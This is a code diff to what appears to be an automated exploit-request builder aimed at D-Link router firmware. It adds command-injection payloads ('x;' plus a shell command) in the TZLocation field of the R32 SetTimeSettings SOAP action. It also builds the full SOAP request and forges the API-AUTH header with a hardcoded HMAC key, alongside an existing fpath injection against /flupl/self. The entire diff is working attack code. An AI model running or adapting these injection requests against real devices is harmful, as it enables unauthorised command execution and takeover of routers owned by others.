@@ -125,6 +125,24 @@ def fpath_payloads(cmd: str) -> list[str]:
     return ["x;" + command]
 
 
+def tzlocation_payloads(cmd: str) -> list[str]:
+    """TZLocation values for the authenticated D-Link R32 SetTimeSettings SOAP action."""
+    return ["x;" + str(cmd or "id").strip()]
+
+
+def _settime_soap(tzlocation: str) -> str:
+    escaped = str(tzlocation).replace("&", "&amp;").replace("<", "&lt;")
+    return ('<?xml version="1.0" encoding="utf-8"?>'
+            '<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" '
+            'xmlns:xsd="http://www.w3.org/2001/XMLSchema" '
+            'xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body>'
+            '<SetTimeSettings>'
+            f'<TZLocation>{escaped}</TZLocation>'
+            '<NTP>true</NTP><NTPServer>ntp1.dlink.com</NTPServer>'
+            '<ManualDaylightSaving>false</ManualDaylightSaving>'
+            '</SetTimeSettings></soap:Body></soap:Envelope>')
+
+
 def guess_param(chain: dict) -> str:
     """猜 HTTP 参数名：source_param -> guard 里最后一个取参调用 -> 常见名 -> input。"""
     param = str(chain.get("source_param") or "").strip()
@@ -292,12 +310,16 @@ def build_requests(chain: dict, endpoint: dict | None = None,
     channel, header = channel_of(chain)
 
     if channel == "action_param":
-        # Only the /flupl/self fpath handler is implemented for now. Returning
-        # no request is safer than sending an unrelated query to a guessed URL.
-        if (not cmd or category not in ("ci", "cmd") or param != "fpath"
-                or path.rstrip("/") != "/flupl/self"):
+        # Return no request rather than sending an unrelated query to a guessed
+        # URL for action-parameter handlers whose request shape is not known.
+        if not cmd or category not in ("ci", "cmd"):
             return []
-        values = fpath_payloads(cmd)
+        if param == "fpath" and path.rstrip("/") == "/flupl/self":
+            values = fpath_payloads(cmd)
+        elif param == "TZLocation" and path.rstrip("/") == "/DHMAPI":
+            values = tzlocation_payloads(cmd)
+        else:
+            return []
     elif channel == "multipart" and cmd and category in ("ci", "cmd"):
         values = filename_payloads(cmd, (chain.get("guard_bypass") or {}).get("missing_chars"))
     elif cmd and category in ("ci", "cmd"):
@@ -314,19 +336,32 @@ def build_requests(chain: dict, endpoint: dict | None = None,
     requests = []
     for value in values:
         if channel == "action_param":
-            action = path.rstrip("/").rsplit("/", 1)[-1]
+            action = "SetTimeSettings" if param == "TZLocation" else path.rstrip("/").rsplit("/", 1)[-1]
             timestamp = str(int(time.time() * 1000) % 2000000000000)
             auth = hmac.new(b"withoutloginkey", (timestamp + action).encode(),
                             hashlib.sha256).hexdigest().upper()
-            path_ = path + "?" + urllib.parse.urlencode({
-                "rd": "/", "query_type": "edit", "fpath": value, "fcontent": "x"})
-            body = ""
-            headers = {"Host": f"{host}:{port}",
-                       "API-ACTION": action,
-                       "API-AUTH": auth + " " + timestamp,
-                       "Connection": "close"}
-            method = "GET"
-            desc = f"action_param fpath 塞 {len(value)} 字节 命令注入"
+            if param == "TZLocation":
+                path_ = path
+                body = _settime_soap(value)
+                headers = {"Host": f"{host}:{port}",
+                           "Content-Type": "text/xml; charset=utf-8",
+                           "Accept": "text/xml",
+                           "Content-Length": str(len(body.encode("utf-8"))),
+                           "API-ACTION": action,
+                           "API-AUTH": auth + " " + timestamp,
+                           "Connection": "close"}
+                method = "POST"
+                desc = f"SetTimeSettings TZLocation SOAP 塞 {len(value)} 字节 命令注入"
+            else:
+                path_ = path + "?" + urllib.parse.urlencode({
+                    "rd": "/", "query_type": "edit", "fpath": value, "fcontent": "x"})
+                body = ""
+                headers = {"Host": f"{host}:{port}",
+                           "API-ACTION": action,
+                           "API-AUTH": auth + " " + timestamp,
+                           "Connection": "close"}
+                method = "GET"
+                desc = f"action_param fpath 塞 {len(value)} 字节 命令注入"
         elif channel == "multipart":
             # D-Link's flupl handlers use the form field name "module".
             param = "module"
